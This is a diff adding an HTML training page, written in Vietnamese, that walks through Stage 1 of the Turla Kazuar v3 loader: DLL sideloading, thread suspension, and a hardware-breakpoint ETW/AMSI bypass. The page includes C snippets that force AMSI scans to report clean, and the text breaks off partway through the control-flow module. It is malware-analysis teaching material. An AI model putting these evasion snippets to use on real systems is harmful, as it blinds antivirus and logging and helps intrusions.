@@ -1,0 +1,994 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Kazuar v3 Loader — Stage 1 Deep Dive Course</title>
+<style>
+:root {
+  --bg: #faf8f5; --bg-alt: #f0ece6; --text: #2d2a26; --text-muted: #6b6560;
+  --accent: #c0392b; --accent-light: #e74c3c20; --accent-bg: #fdf2f0;
+  --code-bg: #1e1e2e; --code-text: #cdd6f4; --code-comment: #6c7086;
+  --code-keyword: #cba6f7; --code-string: #a6e3a1; --code-func: #89b4fa;
+  --code-type: #f9e2af; --code-num: #fab387;
+  --border: #d4cfc8; --shadow: rgba(0,0,0,0.06);
+  --success: #27ae60; --warning: #f39c12; --info: #2980b9;
+}
+* { margin: 0; padding: 0; box-sizing: border-box; }
+body { font-family: 'Segoe UI', system-ui, sans-serif; background: var(--bg); color: var(--text); line-height: 1.7; }
+.container { max-width: 860px; margin: 0 auto; padding: 0 24px; }
+
+/* NAV */
+nav { position: sticky; top: 0; z-index: 100; background: var(--code-bg); padding: 12px 0; border-bottom: 3px solid var(--accent); }
+nav .container { display: flex; align-items: center; gap: 16px; overflow-x: auto; }
+nav a { color: var(--code-text); text-decoration: none; font-size: 13px; white-space: nowrap; padding: 4px 10px; border-radius: 4px; transition: .2s; }
+nav a:hover, nav a.active { background: var(--accent); color: #fff; }
+nav .brand { font-weight: 700; font-size: 15px; color: var(--accent); margin-right: 8px; flex-shrink: 0; }
+
+/* HERO */
+.hero { background: var(--code-bg); color: var(--code-text); padding: 60px 0 50px; text-align: center; }
+.hero h1 { font-size: 2.2em; margin-bottom: 12px; }
+.hero h1 span { color: var(--accent); }
+.hero p { color: var(--code-comment); font-size: 1.05em; max-width: 600px; margin: 0 auto; }
+
+/* MODULE */
+.module { padding: 50px 0 40px; border-bottom: 1px solid var(--border); }
+.module:nth-child(even) { background: var(--bg-alt); }
+.module-num { display: inline-block; background: var(--accent); color: #fff; font-size: 12px; font-weight: 700; padding: 3px 10px; border-radius: 12px; letter-spacing: 1px; text-transform: uppercase; margin-bottom: 10px; }
+.module h2 { font-size: 1.7em; margin-bottom: 6px; }
+.module h3 { font-size: 1.25em; margin: 30px 0 12px; color: var(--accent); border-left: 3px solid var(--accent); padding-left: 12px; }
+
+/* BOXES */
+.box { border-radius: 8px; padding: 18px 20px; margin: 20px 0; }
+.box-why { background: var(--accent-bg); border-left: 4px solid var(--accent); }
+.box-analogy { background: #eef6ff; border-left: 4px solid var(--info); }
+.box-blog { background: #f0faf0; border-left: 4px solid var(--success); }
+.box-warn { background: #fff8e1; border-left: 4px solid var(--warning); }
+.box-label { font-weight: 700; font-size: 13px; text-transform: uppercase; letter-spacing: .5px; margin-bottom: 6px; display: block; }
+.box-why .box-label { color: var(--accent); }
+.box-analogy .box-label { color: var(--info); }
+.box-blog .box-label { color: var(--success); }
+.box-warn .box-label { color: var(--warning); }
+
+/* CODE */
+pre { background: var(--code-bg); color: var(--code-text); border-radius: 8px; padding: 18px 20px; overflow-x: auto; font-size: 13.5px; line-height: 1.6; margin: 16px 0; font-family: 'Cascadia Code', 'Consolas', monospace; }
+code { font-family: inherit; }
+.hl-kw { color: var(--code-keyword); } .hl-str { color: var(--code-string); }
+.hl-fn { color: var(--code-func); } .hl-tp { color: var(--code-type); }
+.hl-cm { color: var(--code-comment); font-style: italic; } .hl-num { color: var(--code-num); }
+.inline-code { background: #e8e4de; padding: 2px 7px; border-radius: 4px; font-family: 'Cascadia Code', 'Consolas', monospace; font-size: 0.9em; }
+
+/* TRANSLATE — code vs Vietnamese */
+.translate { display: grid; grid-template-columns: 1fr 1fr; gap: 0; margin: 20px 0; border-radius: 8px; overflow: hidden; border: 1px solid var(--border); }
+.translate-code { background: var(--code-bg); color: var(--code-text); padding: 16px; font-family: 'Cascadia Code', 'Consolas', monospace; font-size: 13px; line-height: 1.8; }
+.translate-explain { background: #fefcf9; padding: 16px; font-size: 14px; line-height: 1.8; }
+.translate-explain .line { padding: 2px 0; border-bottom: 1px solid #f0ece6; }
+.translate-explain .line:last-child { border: none; }
+@media(max-width:700px) { .translate { grid-template-columns: 1fr; } }
+
+/* FLOW DIAGRAM */
+.flow { margin: 24px 0; }
+.flow-step { display: flex; align-items: flex-start; gap: 16px; margin-bottom: 0; }
+.flow-num { width: 36px; height: 36px; background: var(--accent); color: #fff; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-weight: 700; font-size: 14px; flex-shrink: 0; }
+.flow-line { width: 2px; height: 24px; background: var(--border); margin-left: 17px; }
+.flow-content { padding-bottom: 4px; }
+.flow-content strong { color: var(--accent); }
+.flow-process { font-size: 12px; color: var(--text-muted); background: #e8e4de; padding: 1px 8px; border-radius: 10px; margin-left: 4px; }
+
+/* QUIZ */
+.quiz { background: var(--bg-alt); border: 2px solid var(--border); border-radius: 10px; padding: 24px; margin: 24px 0; }
+.quiz h4 { color: var(--accent); margin-bottom: 14px; font-size: 1.05em; }
+.quiz-opt { display: block; padding: 10px 14px; margin: 6px 0; border: 2px solid var(--border); border-radius: 6px; cursor: pointer; transition: .2s; font-size: 14px; }
+.quiz-opt:hover { border-color: var(--accent); background: var(--accent-light); }
+.quiz-opt.correct { border-color: var(--success); background: #e8f8ef; }
+.quiz-opt.wrong { border-color: var(--accent); background: #fde8e8; }
+.quiz-feedback { margin-top: 12px; padding: 10px 14px; border-radius: 6px; display: none; font-size: 14px; }
+
+/* PROCESS MAP */
+.process-map { display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap: 12px; margin: 20px 0; }
+.process-card { background: #fff; border: 1px solid var(--border); border-radius: 8px; padding: 14px; text-align: center; box-shadow: 0 2px 4px var(--shadow); }
+.process-card .icon { font-size: 28px; margin-bottom: 6px; }
+.process-card h5 { font-size: 14px; color: var(--accent); margin-bottom: 4px; }
+.process-card p { font-size: 12px; color: var(--text-muted); }
+
+/* TABS */
+.tabs { margin: 20px 0; }
+.tab-buttons { display: flex; gap: 0; border-bottom: 2px solid var(--border); }
+.tab-btn { padding: 8px 18px; border: none; background: none; cursor: pointer; font-size: 14px; color: var(--text-muted); border-bottom: 2px solid transparent; margin-bottom: -2px; transition: .2s; }
+.tab-btn.active { color: var(--accent); border-bottom-color: var(--accent); font-weight: 600; }
+.tab-content { display: none; padding: 16px 0; }
+.tab-content.active { display: block; }
+
+/* FOOTER */
+footer { background: var(--code-bg); color: var(--code-comment); padding: 30px 0; text-align: center; font-size: 13px; }
+footer a { color: var(--code-func); }
+</style>
+</head>
+<body>
+
+<nav>
+<div class="container">
+  <span class="brand">Kazuar v3</span>
+  <a href="#m0">Tong quan</a>
+  <a href="#m1">DLL Sideloading</a>
+  <a href="#m2">Thread Suspend</a>
+  <a href="#m3">ETW/AMSI Bypass</a>
+  <a href="#m4">Control Flow</a>
+  <a href="#m5">WMI Registry</a>
+  <a href="#m6">Shell COM Folder</a>
+  <a href="#m7">ADODB.Stream</a>
+  <a href="#m8">Decrypt Payload</a>
+  <a href="#m9">COM Activate</a>
+  <a href="#m10">Full Flow</a>
+</div>
+</nav>
+
+<div class="hero">
+<div class="container">
+  <h1>Kazuar v3 Loader — <span>Stage 1</span></h1>
+  <p>Khoa hoc giai thich tung buoc cach Turla APT dung COM Abuse de trien khai malware, mapping voi bai blog goc va simulation code</p>
+</div>
+</div>
+
+<!-- =============== MODULE 0: TONG QUAN =============== -->
+<section class="module" id="m0">
+<div class="container">
+<span class="module-num">Module 0</span>
+<h2>Buc tranh tong the</h2>
+
+<p>Kazuar la backdoor cua nhom <strong>Turla</strong> (con goi la Snake, Venomous Bear) — mot trong nhung nhom APT nguy hiem nhat the gioi, duoc cho la lien ket voi tinh bao Nga. Blog goc cua Dominik Reichel (r136a1.dev) phan tich chi tiet cach Kazuar v3 Loader hoat dong.</p>
+
+<div class="box box-why">
+<span class="box-label">Tai sao phai hieu Stage 1?</span>
+Stage 1 la "nguoi gac cong" — no quyet dinh moi thu co chay duoc hay khong. Neu Stage 1 bi phat hien, toan bo chien dich that bai. Vi vay Turla bo rat nhieu ky thuat evasion vao day.
+</div>
+
+<h3>3 Stage cua Kazuar v3</h3>
+<div class="process-map">
+  <div class="process-card">
+    <div class="icon">📦</div>
+    <h5>Stage 0 — Delivery</h5>
+    <p>VBScript tai 5 file xuong may nan nhan, chay hpbprndi.exe</p>
+  </div>
+  <div class="process-card" style="border-color: var(--accent); border-width: 2px;">
+    <div class="icon">🔧</div>
+    <h5>Stage 1 — Native Loader</h5>
+    <p>DLL sideloading, evasion, decrypt, drop .NET assembly, dang ky COM</p>
+  </div>
+  <div class="process-card">
+    <div class="icon">🎯</div>
+    <h5>Stage 2 — .NET Loader</h5>
+    <p>Decrypt 3 payload chinh (KERNEL, WORKER, BRIDGE), chay Kazuar</p>
+  </div>
+</div>
+
+<div class="box box-blog">
+<span class="box-label">Blog goc noi gi</span>
+Blog mo ta DLL export 4 ham: <strong>Fxmbrfqx</strong> (suspend threads), <strong>Qtupnngh</strong> (control flow + main logic), <strong>Iotnj</strong> va <strong>Waoqmz</strong> (redirection code). DllMain la "nha dieu hanh", goi cac ham nay theo thu tu thong qua callback APIs (EnumWindows, EnumSystemCodePagesW...).
+</div>
+
+<h3>Full Flow cua Stage 1 (theo thu tu)</h3>
+<div class="flow">
+  <div class="flow-step"><div class="flow-num">1</div><div class="flow-content"><strong>Suspend threads</strong> — Dong bang toan bo thread khac <span class="flow-process">hpbprndi.exe</span></div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">2</div><div class="flow-content"><strong>ETW/AMSI bypass</strong> — Tat logging va antivirus scanning <span class="flow-process">trong process</span></div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">3</div><div class="flow-content"><strong>Control Flow Redirection</strong> — Hook LoadLibrary return address <span class="flow-process">trong process</span></div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">4</div><div class="flow-content"><strong>Decrypt payload</strong> — Giai ma .NET assembly trong memory <span class="flow-process">trong process</span></div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">5</div><div class="flow-content"><strong>WMI Registry</strong> — Copy ADODB.Stream registration vao HKCU <span class="flow-process">wmiprvse.exe</span></div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">6</div><div class="flow-content"><strong>Shell COM Folder</strong> — Tao folder C:\ProgramData\WindowsSupport\... <span class="flow-process">explorer.exe</span></div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">7</div><div class="flow-content"><strong>ADODB.Stream</strong> — Ghi file .NET assembly ra disk <span class="flow-process">trong process</span></div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">8</div><div class="flow-content"><strong>WMI Registry (lan 2)</strong> — Dang ky 3 COM CLSIDs <span class="flow-process">wmiprvse.exe</span></div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">9</div><div class="flow-content"><strong>CoCreateInstance</strong> — Kich hoat Stage 2 trong dllhost.exe <span class="flow-process">dllhost.exe</span></div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">10</div><div class="flow-content"><strong>Resume threads</strong> — Mo dong bang, hpbprndi.exe tiep tuc binh thuong</div></div>
+</div>
+
+<div class="box box-analogy">
+<span class="box-label">Vi du thuc te</span>
+Tuong tuong ban la ten trom dot nhap vao toa nha. Buoc 1: tat camera an ninh (ETW/AMSI bypass). Buoc 2: khoa cua phong bao ve (thread suspend). Buoc 3: di cua sau thay vi cua chinh (control flow redirect). Buoc 4-8: mang do an cap vao, cat giau vao noi bi mat (decrypt + drop + COM). Buoc 9: goi dong bon vao lam phan con lai (activate Stage 2). Buoc 10: mo cua phong bao ve lai, lam nhu khong co gi xay ra.
+</div>
+
+</div>
+</section>
+
+<!-- =============== MODULE 1: DLL SIDELOADING =============== -->
+<section class="module" id="m1">
+<div class="container">
+<span class="module-num">Module 1</span>
+<h2>DLL Sideloading — Cua truoc hop phap</h2>
+
+<p>DLL Sideloading la ky thuat <strong>loi dung chuong trinh hop phap de load malware DLL</strong>. Thay vi chay malware truc tiep (de bi phat hien), Turla dung mot chuong trinh co chu ky so hop phap cua HP de "keo" malware DLL vao.</p>
+
+<div class="box box-analogy">
+<span class="box-label">Vi du</span>
+Giong nhu ban khong the mang sung qua cua an ninh san bay, nhung ban co the nho mot phi cong (nguoi duoc tin tuong) xach ho va dua lai cho ban ben trong.
+</div>
+
+<h3>MFC Satellite DLL — Diem yeu cua hpbprndi.exe</h3>
+<p>File <span class="inline-code">hpbprndi.exe</span> la chuong trinh cai dat may in cua HP — 100% hop phap, co chu ky so. Nhung no co mot "thoi quen": khi khoi dong, no tu dong tim va load file <span class="inline-code">hpbprndiLOC.dll</span> (MFC Localization Satellite DLL) tu cung folder.</p>
+
+<p>Windows co quy tac: khi mot EXE goi <span class="inline-code">LoadLibrary("hpbprndiLOC.dll")</span> ma khong chi dinh duong dan day du, Windows se <strong>tim trong folder chua EXE truoc</strong>. Day chinh la diem bi loi dung.</p>
+
+<div class="translate">
+<div class="translate-code">
+<span class="hl-cm">// Windows load DLL theo thu tu:</span>
+<span class="hl-num">1.</span> Folder chua EXE      <span class="hl-cm">// &lt;-- TIM O DAY TRUOC</span>
+<span class="hl-num">2.</span> System32
+<span class="hl-num">3.</span> Windows
+<span class="hl-num">4.</span> Current directory
+<span class="hl-num">5.</span> PATH folders
+
+<span class="hl-cm">// Turla dat malware DLL cung folder voi EXE</span>
+C:\...\Printer\Driver\
+  ├── hpbprndi.exe       <span class="hl-cm">// HP printer (hop phap)</span>
+  ├── hpbprndiLOC.dll    <span class="hl-cm">// MALWARE (gia mao)</span>
+  ├── jayb.dadk          <span class="hl-cm">// Encrypted KERNEL</span>
+  ├── kgjlj.sil          <span class="hl-cm">// Encrypted WORKER</span>
+  └── pkrfsu.ldy         <span class="hl-cm">// Encrypted BRIDGE</span>
+</div>
+<div class="translate-explain">
+  <div class="line"><strong>Thu tu tim DLL:</strong> Windows uu tien folder chua EXE. Day la DLL Search Order — mot co che binh thuong nhung bi loi dung.</div>
+  <div class="line"><strong>Folder Structure:</strong> Turla dat tat ca file vao cung folder. EXE hop phap, DLL la malware, 3 file con lai la payload ma hoa.</div>
+  <div class="line"><strong>Ket qua:</strong> Khi EXE chay, no load malware DLL thay vi DLL goc cua HP. Task Manager chi hien thi hpbprndi.exe — tron mat moi nguoi.</div>
+</div>
+</div>
+
+<h3>Mapping voi code simulation</h3>
+<p>Trong simulation cua chung ta, file <span class="inline-code">dllmain.c</span> chinh la entry point — ham <span class="inline-code">DllMain()</span> duoc Windows goi tu dong khi DLL duoc load:</p>
+
+<pre><code><span class="hl-tp">BOOL WINAPI</span> <span class="hl-fn">DllMain</span>(<span class="hl-tp">HINSTANCE</span> hinstDLL, <span class="hl-tp">DWORD</span> fdwReason, <span class="hl-tp">LPVOID</span> lpvReserved) {
+    <span class="hl-kw">if</span> (fdwReason != DLL_PROCESS_ATTACH)   <span class="hl-cm">// Chi chay khi DLL vua duoc load</span>
+        <span class="hl-kw">return</span> <span class="hl-num">TRUE</span>;
+
+    <span class="hl-cm">// == TAT CA STAGE 1 BAT DAU TU DAY ==</span>
+    ...
+}</code></pre>
+
+<div class="box box-blog">
+<span class="box-label">Blog goc noi gi</span>
+Blog: "DllMain is the orchestrator that calls the other exports in a nested way. It uses callback-based APIs (EnumWindows, EnumSystemCodePagesW, EnumResourceTypesW, EnumDesktopsW) to redirect control flow." Kazuar that su dung callback APIs de che giau flow — simulation cua chung ta don gian hoa bang cach goi truc tiep.
+</div>
+
+<div class="quiz" data-quiz="q1">
+<h4>Kiem tra hieu biet</h4>
+<p>Tai sao Turla dung hpbprndi.exe (chuong trinh cua HP) thay vi chay malware truc tiep?</p>
+<div class="quiz-opt" data-correct="false" onclick="checkQuiz(this)">Vi chuong trinh HP chay nhanh hon</div>
+<div class="quiz-opt" data-correct="true" onclick="checkQuiz(this)">Vi hpbprndi.exe co chu ky so hop phap, it bi nghi ngo va co the bypass cac chinh sach application whitelisting</div>
+<div class="quiz-opt" data-correct="false" onclick="checkQuiz(this)">Vi HP cho phep su dung chuong trinh cua ho de lam gi cung duoc</div>
+<div class="quiz-feedback"></div>
+</div>
+
+</div>
+</section>
+
+<!-- =============== MODULE 2: THREAD SUSPEND =============== -->
+<section class="module" id="m2">
+<div class="container">
+<span class="module-num">Module 2</span>
+<h2>Thread Suspension — Dong bang moi thu</h2>
+
+<p>Viec dau tien Stage 1 lam (qua ham <strong>Fxmbrfqx</strong>) la <strong>tam dung tat ca thread khac</strong> trong process hpbprndi.exe. Chi thread cua malware duoc phep chay.</p>
+
+<div class="box box-why">
+<span class="box-label">Tai sao phai suspend?</span>
+<strong>1) Tranh xung dot:</strong> Khi malware dang sua doi bo nho (hook return address, set hardware breakpoints), neu thread khac cung dang chay song song, chung co the truy cap vao dung cho dang bi sua → crash hoac hanh vi bat thuong.<br>
+<strong>2) Anti-debug:</strong> Debugger thuong dung thread rieng de giam sat — suspend het thi debugger cung bi "dong bang".<br>
+<strong>3) Anti-scanner:</strong> Mot so scanner chay trong cung process (nhu AMSI provider) — suspend chung truoc khi bypass.
+</div>
+
+<h3>Cach hoat dong</h3>
+<div class="flow">
+  <div class="flow-step"><div class="flow-num">1</div><div class="flow-content"><strong>CreateToolhelp32Snapshot</strong> — Chup "anh" tat ca thread dang chay tren he thong</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">2</div><div class="flow-content"><strong>Thread32First/Next</strong> — Duyet tung thread mot trong "buc anh"</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">3</div><div class="flow-content"><strong>Loc:</strong> Chi lay thread thuoc process hien tai (dwPid) VA khong phai thread cua minh (dwTid)</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">4</div><div class="flow-content"><strong>SuspendThread</strong> — Dong bang tung thread mot</div></div>
+</div>
+
+<h3>Code va giai thich</h3>
+<div class="translate">
+<div class="translate-code">
+<span class="hl-tp">BOOL</span> <span class="hl-fn">SuspendOtherThreads</span>() {
+    <span class="hl-tp">DWORD</span> dwPid = <span class="hl-fn">GetCurrentProcessId</span>();
+    <span class="hl-tp">DWORD</span> dwTid = <span class="hl-fn">GetCurrentThreadId</span>();
+
+    <span class="hl-tp">HANDLE</span> hSnap = <span class="hl-fn">CreateToolhelp32Snapshot</span>(
+        TH32CS_SNAPTHREAD, <span class="hl-num">0</span>);
+
+    <span class="hl-tp">THREADENTRY32</span> te = { .dwSize = <span class="hl-kw">sizeof</span>(THREADENTRY32) };
+    <span class="hl-kw">if</span> (<span class="hl-fn">Thread32First</span>(hSnap, &amp;te)) {
+        <span class="hl-kw">do</span> {
+            <span class="hl-kw">if</span> (te.th32OwnerProcessID == dwPid
+                &amp;&amp; te.th32ThreadID != dwTid) {
+                <span class="hl-tp">HANDLE</span> hThread = <span class="hl-fn">OpenThread</span>(
+                    THREAD_SUSPEND_RESUME,
+                    FALSE, te.th32ThreadID);
+                <span class="hl-fn">SuspendThread</span>(hThread);
+                <span class="hl-fn">CloseHandle</span>(hThread);
+            }
+        } <span class="hl-kw">while</span> (<span class="hl-fn">Thread32Next</span>(hSnap, &amp;te));
+    }
+    <span class="hl-fn">CloseHandle</span>(hSnap);
+}
+</div>
+<div class="translate-explain">
+  <div class="line"><strong>Lay ID cua minh:</strong> Can biet minh la ai (PID + TID) de khong tu dong bang chinh minh</div>
+  <div class="line"><strong>Chup snapshot:</strong> Nhu chup anh danh sach thread. Flag TH32CS_SNAPTHREAD = "toi muon xem tat ca thread"</div>
+  <div class="line"><strong>Khoi tao struct:</strong> THREADENTRY32 chua thong tin moi thread. Phai set dwSize truoc khi dung</div>
+  <div class="line"><strong>Vong lap duyet:</strong> Thread32First lay thread dau tien, Thread32Next lay tiep cho den het</div>
+  <div class="line"><strong>Dieu kien loc:</strong> Chi quan tam thread cung process (dwPid) nhung khong phai minh (dwTid)</div>
+  <div class="line"><strong>Dong bang:</strong> OpenThread mo handle, SuspendThread dung thread, CloseHandle tra handle</div>
+</div>
+</div>
+
+<div class="box box-analogy">
+<span class="box-label">Vi du</span>
+Tuong tuong ban vao phong lam viec chung. Truoc khi lam chuyen "mo am" (hook code), ban bao "moi nguoi nghi 5 phut" (SuspendThread). Chi ban lam viec. Xong roi ban bao "tiep tuc di" (ResumeThread). Khong ai thay ban lam gi.
+</div>
+
+<div class="quiz" data-quiz="q2">
+<h4>Kiem tra hieu biet</h4>
+<p>Dieu kien <span class="inline-code">te.th32ThreadID != dwTid</span> de lam gi?</p>
+<div class="quiz-opt" data-correct="false" onclick="checkQuiz(this)">De chi suspend thread chinh</div>
+<div class="quiz-opt" data-correct="true" onclick="checkQuiz(this)">De tranh tu suspend chinh minh — neu malware thread bi dong bang thi khong ai giai phong duoc</div>
+<div class="quiz-opt" data-correct="false" onclick="checkQuiz(this)">De tang toc do xu ly</div>
+<div class="quiz-feedback"></div>
+</div>
+
+</div>
+</section>
+
+<!-- =============== MODULE 3: ETW/AMSI BYPASS =============== -->
+<section class="module" id="m3">
+<div class="container">
+<span class="module-num">Module 3</span>
+<h2>Patchless ETW/AMSI Bypass — Vo hinh truoc tat ca</h2>
+
+<p>Day la ky thuat <strong>tinh vi nhat</strong> cua Stage 1. Thay vi sua doi (patch) code cua Windows nhu malware thong thuong, Kazuar dung <strong>Hardware Breakpoints</strong> — mot co che debug cua CPU — de can thiep vao ham bao mat <strong>ma khong thay doi mot byte nao trong memory</strong>.</p>
+
+<h3>ETW va AMSI la gi?</h3>
+<div class="process-map">
+  <div class="process-card">
+    <div class="icon">📡</div>
+    <h5>ETW (Event Tracing for Windows)</h5>
+    <p>He thong logging cua Windows. Moi khi process lam gi (load DLL, tao file, ket noi mang...), ETW ghi lai. EDR/antivirus doc ETW de phat hien hanh vi bat thuong.</p>
+  </div>
+  <div class="process-card">
+    <div class="icon">🛡️</div>
+    <h5>AMSI (Antimalware Scan Interface)</h5>
+    <p>Windows goi AMSI truoc khi thuc thi script/code. AMSI gui noi dung cho antivirus quet. Neu la malware → bi chan.</p>
+  </div>
+</div>
+
+<div class="box box-why">
+<span class="box-label">Tai sao "patchless"?</span>
+Malware thong thuong sua byte dau tien cua ham (nhu ghi <span class="inline-code">RET</span> vao dau ham) de vo hieu hoa. Nhung EDR co the phat hien "ai do da sua bo nho cua ntdll.dll". Patchless bypass <strong>khong sua gi ca</strong> — no dung co che CPU (debug registers) de chan ham, nen khong de lai dau vet trong memory.
+</div>
+
+<h3>Hardware Breakpoints — Debug Registers</h3>
+<p>CPU x86-64 co 4 thanh ghi debug dac biet: <strong>Dr0, Dr1, Dr2, Dr3</strong>. Moi thanh ghi co the chua 1 dia chi. Khi CPU thuc thi lenh tai dia chi do → CPU tu dong phat sinh exception <span class="inline-code">EXCEPTION_SINGLE_STEP</span>.</p>
+
+<p>Thanh ghi <strong>Dr7</strong> la "cong tac": no quyet dinh Dr0-Dr3 nao dang hoat dong.</p>
+
+<div class="translate">
+<div class="translate-code">
+ctx.Dr0 = (ULONG_PTR)<span class="hl-fn">g_pNtTraceControl</span>;
+ctx.Dr7 |= <span class="hl-num">0x1</span>;   <span class="hl-cm">// Bat Dr0</span>
+
+ctx.Dr1 = (ULONG_PTR)<span class="hl-fn">g_pAmsiScanBuffer</span>;
+ctx.Dr7 |= <span class="hl-num">0x4</span>;   <span class="hl-cm">// Bat Dr1</span>
+</div>
+<div class="translate-explain">
+  <div class="line"><strong>Dr0 = NtTraceControl:</strong> Dat "bay" tai ham ETW. Khi bat ky ai goi ham nay → CPU ngat</div>
+  <div class="line"><strong>Dr7 bit 0 (0x1):</strong> "Bat cong tac" cho Dr0. Khong bat = Dr0 bi bo qua</div>
+  <div class="line"><strong>Dr1 = AmsiScanBuffer:</strong> Dat "bay" tai ham AMSI. Moi lan scan → CPU ngat</div>
+  <div class="line"><strong>Dr7 bit 2 (0x4):</strong> "Bat cong tac" cho Dr1</div>
+</div>
+</div>
+
+<h3>VEH — Nguoi xu ly exception</h3>
+<p>Khi CPU ngat (vi cham breakpoint), Windows goi <strong>Vectored Exception Handler</strong> (VEH) dau tien. Kazuar dang ky VEH cua minh de "bat" exception va xu ly:</p>
+
+<div class="tabs">
+<div class="tab-buttons">
+  <button class="tab-btn active" onclick="switchTab(this, 'etw-tab')">ETW Bypass</button>
+  <button class="tab-btn" onclick="switchTab(this, 'amsi-tab')">AMSI Bypass</button>
+</div>
+<div class="tab-content active" id="etw-tab">
+<div class="translate">
+<div class="translate-code">
+<span class="hl-kw">if</span> (addr == g_pNtTraceControl) {
+    <span class="hl-cm">// Lay return address tu stack</span>
+    ULONG_PTR ret = *(ULONG_PTR*)ctx-&gt;Rsp;
+    <span class="hl-cm">// Nhay thang ve caller</span>
+    ctx-&gt;Rip = ret;
+    ctx-&gt;Rsp += <span class="hl-num">8</span>;
+    <span class="hl-kw">return</span> EXCEPTION_CONTINUE_EXECUTION;
+}
+</div>
+<div class="translate-explain">
+  <div class="line"><strong>Kiem tra dia chi:</strong> Co phai NtTraceControl bi cham khong?</div>
+  <div class="line"><strong>Lay return address:</strong> Doc 8 byte dau tien tren stack — day la dia chi ma caller mong doi ham se quay ve</div>
+  <div class="line"><strong>Nhay ve:</strong> Thay vi chay NtTraceControl, thay doi RIP (con tro lenh) de quay lai ngay caller. Ham khong bao gio duoc thuc thi!</div>
+  <div class="line"><strong>RSP += 8:</strong> Dieu chinh stack nhu the ham da return binh thuong</div>
+  <div class="line"><strong>Ket qua:</strong> ETW khong ghi duoc gi — tuong nhu khong co gi xay ra</div>
+</div>
+</div>
+</div>
+<div class="tab-content" id="amsi-tab">
+<div class="translate">
+<div class="translate-code">
+<span class="hl-kw">if</span> (addr == g_pAmsiScanBuffer) {
+    <span class="hl-cm">// Lay con tro ket qua scan (tham so thu 6)</span>
+    PULONG pResult = *(PULONG*)(ctx-&gt;Rsp + <span class="hl-num">48</span>);
+    *pResult = <span class="hl-num">0</span>;   <span class="hl-cm">// AMSI_RESULT_CLEAN</span>
+    <span class="hl-cm">// Nhay ve va bao S_OK</span>
+    ULONG_PTR ret = *(ULONG_PTR*)ctx-&gt;Rsp;
+    ctx-&gt;Rip = ret;
+    ctx-&gt;Rsp += <span class="hl-num">8</span>;
+    ctx-&gt;Rax = S_OK;
+    <span class="hl-kw">return</span> EXCEPTION_CONTINUE_EXECUTION;
+}
+</div>
+<div class="translate-explain">
+  <div class="line"><strong>Kiem tra dia chi:</strong> Co phai AmsiScanBuffer bi cham khong?</div>
+  <div class="line"><strong>Sua ket qua:</strong> Tham so cuoi cua AmsiScanBuffer la con tro den ket qua scan. Set = 0 (CLEAN) nghia la "khong co malware"</div>
+  <div class="line"><strong>Return S_OK:</strong> Dat RAX = S_OK de caller nghi rang AMSI da quet thanh cong va tim thay: SACH!</div>
+  <div class="line"><strong>Ket qua:</strong> Antivirus nhan bao cao "khong co gi bat thuong" — malware duoc phep chay</div>
+</div>
+</div>
+</div>
+</div>
+
+<h3>NtContinue — Kich hoat breakpoint</h3>
+<p>Sau khi set Dr0/Dr1/Dr7 trong struct CONTEXT, Kazuar goi <span class="inline-code">NtContinue(&ctx, FALSE)</span>. Day la ham cua ntdll — no <strong>ap dung CONTEXT moi cho thread hien tai</strong>, bao gom debug registers. Sau lenh nay, breakpoints bat dau hoat dong.</p>
+
+<div class="box box-warn">
+<span class="box-label">Luu y quan trong</span>
+Kazuar dung <span class="inline-code">NtContinue</span> thay vi <span class="inline-code">SetThreadContext</span> vi SetThreadContext yeu cau thread phai bi suspend truoc. NtContinue hoat dong tren chinh thread dang chay — khong can suspend, khong de lai trace tren API monitor.
+</div>
+
+<div class="box box-blog">
+<span class="box-label">Blog goc</span>
+"This uses hardware breakpoints, not byte patches. It registers a vectored exception handler, resolves NtTraceControl and AmsiScanBuffer, takes a thread context with GetThreadContext, sets Dr0/Dr1 and Dr7, and commits the change with NtContinue." — POC: github.com/TheEnergyStory/PatchlessEtwAndAmsiBypass
+</div>
+
+<div class="quiz" data-quiz="q3">
+<h4>Kiem tra hieu biet</h4>
+<p>Tai sao ky thuat nay goi la "patchless"?</p>
+<div class="quiz-opt" data-correct="false" onclick="checkQuiz(this)">Vi no khong can quyen admin</div>
+<div class="quiz-opt" data-correct="false" onclick="checkQuiz(this)">Vi no chi hoat dong tren Windows 10</div>
+<div class="quiz-opt" data-correct="true" onclick="checkQuiz(this)">Vi no khong sua doi byte nao trong memory cua ntdll/amsi — chi dung debug registers cua CPU de can thiep</div>
+<div class="quiz-feedback"></div>
+</div>
+
+</div>
+</section>
+
+<!-- =============== MODULE 4: CONTROL FLOW REDIRECTION =============== -->
+<section class="module" id="m4">
+<div class="container">
+<span class="module-num">Module 4</span>
+<h2>Control Flow Redirection — Cuop duong ve</h2>
+
+<p>Day la ky thuat dac trung nhat cua Kazuar. Thay vi goi ham malware truc tiep, Kazuar <strong>sua doi noi ma LoadLibrary se quay ve</strong>, de khi LoadLibrary hoan tat, chuong trinh tu nhien "nhay" vao code cua malware.</p>
+
+<div class="box box-why">
+<span class="box-label">Tai sao khong goi truc tiep?</span>
+Neu malware goi ham truc tiep, call stack se cho thay: <span class="inline-code">malware.dll → malicious_function</span>. EDR co the thay dieu nay. Voi CFR, call stack chi hien thi: <span class="inline-code">ntdll → LoadLibraryExW → ... → TargetFunction</span>. Trong nhu mot luong binh thuong cua Windows.
+</div>
+
+<h3>Nguyen ly — Return Address Hooking</h3>
